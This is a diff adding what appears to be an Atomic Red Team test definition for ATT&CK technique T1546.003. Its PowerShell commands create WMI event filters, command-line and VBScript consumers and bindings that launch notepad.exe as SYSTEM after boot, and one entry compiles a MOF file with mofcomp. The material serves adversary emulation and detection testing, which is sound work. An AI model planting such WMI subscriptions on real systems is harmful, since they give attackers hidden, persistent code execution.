@@ -1,0 +1,25 @@
+{
+  "ID": "T1546.003",
+  "Title": "Event Triggered Execution: Windows Management Instrumentation Event Subscription",
+  "Description": "Adversaries establish persistence by creating WMI event subscriptions (filters, consumers, and bindings) that automatically execute malicious code when a specified system event occurs.",
+  "atomic_tests": [
+    {
+      "title": "Persistence via WMI Event Subscription - CommandLineEventConsumer",
+      "auto_generated_guid": "3c64f177-28e2-49eb-a799-d767b24dd1e0",
+      "description": "Creates a WMI event filter, CommandLineEventConsumer, and filter-to-consumer binding that launches notepad.exe as SYSTEM after the system has been up for several minutes.",
+      "command": "$FilterArgs = @{name='AtomicRedTeam-WMIPersistence-CommandLineEventConsumer-Example';\n                EventNameSpace='root\\CimV2';\n                QueryLanguage=\"WQL\";\n                Query=\"SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 325\"};\n$Filter=New-CimInstance -Namespace root/subscription -ClassName __EventFilter -Property $FilterArgs\n\n$ConsumerArgs = @{name='AtomicRedTeam-WMIPersistence-CommandLineEventConsumer-Example';\n                CommandLineTemplate=\"$($Env:SystemRoot)\\System32\\notepad.exe\";}\n$Consumer=New-CimInstance -Namespace root/subscription -ClassName CommandLineEventConsumer -Property $ConsumerArgs\n\n$FilterToConsumerArgs = @{\nFilter = [Ref] $Filter;\nConsumer = [Ref] $Consumer;\n}\n$FilterToConsumerBinding = New-CimInstance -Namespace root/subscription -ClassName __FilterToConsumerBinding -Property $FilterToConsumerArgs\n"
+    },
+    {
+      "title": "Persistence via WMI Event Subscription - ActiveScriptEventConsumer",
+      "auto_generated_guid": "fecd0dfd-fb55-45fa-a10b-6250272d0832",
+      "description": "Creates a WMI event filter, ActiveScriptEventConsumer running a VBScript, and filter-to-consumer binding that launches notepad.exe as SYSTEM after the system has been up for several minutes.",
+      "command": "$FilterArgs = @{name='AtomicRedTeam-WMIPersistence-ActiveScriptEventConsumer-Example';\n                EventNameSpace='root\\CimV2';\n                QueryLanguage=\"WQL\";\n                Query=\"SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 325\"};\n$Filter=Set-WmiInstance -Class __EventFilter -Namespace \"root\\subscription\" -Arguments $FilterArgs\n\n$ConsumerArgs = @{name='AtomicRedTeam-WMIPersistence-ActiveScriptEventConsumer-Example';\n                ScriptingEngine='VBScript';\n                ScriptText='\n                Set objws = CreateObject(\"Wscript.Shell\")\n                objws.Run \"notepad.exe\", 0, True\n                '}\n$Consumer=Set-WmiInstance -Namespace \"root\\subscription\" -Class ActiveScriptEventConsumer -Arguments $ConsumerArgs\n\n$FilterToConsumerArgs = @{\nFilter = $Filter;\nConsumer = $Consumer;\n}\n$FilterToConsumerBinding = Set-WmiInstance -Namespace 'root/subscription' -Class '__FilterToConsumerBinding' -Arguments $FilterToConsumerArgs\n"
+    },
+    {
+      "title": "Windows MOFComp.exe Load MOF File",
+      "auto_generated_guid": "29786d7e-8916-4de6-9c55-be7b093b2706",
+      "description": "Uses MOFComp.exe to compile and load a local MOF file that adds WMI event subscription classes to the WMI repository.",
+      "command": "#{mofcomp_path} \"#{mof_file}\"\n"
+    }
+  ]
+}
